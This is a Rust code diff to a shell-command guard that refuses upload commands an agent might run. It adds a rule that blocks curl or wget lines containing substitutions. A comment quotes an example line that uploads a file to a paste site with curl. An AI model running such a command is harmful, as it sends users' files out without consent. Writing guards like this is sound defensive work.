@@ -131,7 +131,8 @@ fn mentions(command: &str, worktrees: bool) -> bool {
 /// Why the plugin's hook under `gruntas run pi` refuses a line the guard
 /// cannot read (`unread`), as gruntas did before it judged such lines:
 /// pi's extension has no prompt, so what is not refused runs, and a line
-/// is refused only where an upload is found in it. Its text is searched,
+/// is refused only where an upload is found in it. Only for a line
+/// `unread` holds: one read exactly is the guards' (`refusal`). Its text is searched,
 /// not its grammar: quotes and backslashes out, cut at every `;`, `&`,
 /// `|`, `,`, parenthesis, brace, backquote, redirection and line end (a
 /// substitution, a subshell, a loop's body, a quoted script, a brace
@@ -140,6 +141,11 @@ fn mentions(command: &str, worktrees: bool) -> bool {
 /// reads is searched too. A line that only names a gist or a paste site
 /// (`grep -rn registry $(git ls-files)`, `ls # a gist of it`) runs.
 pub fn unread_upload(command: &str) -> Option<&'static str> {
+    unread(command, false).then(|| spelled_upload(command)).flatten()
+}
+
+/// `unread_upload`'s search of `command`'s text.
+fn spelled_upload(command: &str) -> Option<&'static str> {
     if !mentions(command, false) {
         return None;
     }
@@ -160,9 +166,19 @@ pub fn unread_upload(command: &str) -> Option<&'static str> {
             })
         })
     };
+    // A curl or wget with a substitution or any expansion after it on its
+    // line (`curl -F f=@$(ls | head -1) https://0x0.st`): what it sends, or
+    // where, is not known, so it is refused, as it was before.
+    let computed = text.split('\n').any(|line| {
+        let words: Vec<&str> = line.split_whitespace().collect();
+        (0..words.len()).any(|k| matches!(program(words[k]), Some("curl" | "wget")) && words[k + 1..].iter().any(|w| w.contains(['$', '`']) || w.contains("<(")))
+    });
+    if computed {
+        return Some(UPLOAD);
+    }
     // Cut at `;` too, and not (a `;` in a quoted value: `-F 'f=@log;type=x'`).
     let found = search(&['\n', ';', '&', '|', '(', ')', '{', '}', '`', '<', '>']).or_else(|| search(&['\n', '&', '|', '(', ')', '{', '}', '`', '<', '>']));
-    found.or_else(|| heredocs.iter().filter(|h| read_by_shell(&h.opener)).find_map(|h| unread_upload(&h.body)))
+    found.or_else(|| heredocs.iter().filter(|h| read_by_shell(&h.opener)).find_map(|h| spelled_upload(&h.body)))
 }
 
 /// Whether the command a heredoc was opened in is a shell, which runs it.
